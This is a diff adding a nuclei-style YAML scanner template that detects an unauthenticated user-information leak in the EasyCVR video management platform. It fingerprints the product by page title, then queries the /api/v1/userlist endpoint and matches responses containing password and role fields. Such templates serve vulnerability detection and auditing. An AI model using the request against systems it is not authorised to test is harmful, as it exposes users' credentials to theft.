@@ -1,0 +1,40 @@
+id: easycvr-info-leak
+name: EasyCVR video management - Users Information Exposure
+author: pussycat0x
+severity: high
+description: EasyCVR video management platform has leaked user information
+tags:
+- unauth
+- easycvr
+- misconfig
+- vuln
+- nuclei
+references:
+- https://github.com/wy876/POC/blob/main/EasyCVR%20%E8%A7%86%E9%A2%91%E7%AE%A1%E7%90%86%E5%B9%B3%E5%8F%B0%E5%AD%98%E5%9C%A8%E7%94%A8%E6%88%B7%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2.md
+info:
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /
+  redirects: false
+- method: GET
+  path:
+  - /api/v1/userlist?pageindex=0&pagesize=10
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - count
+    - Password
+    - RoleId
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(body_1, "<title>EasyCVR"))
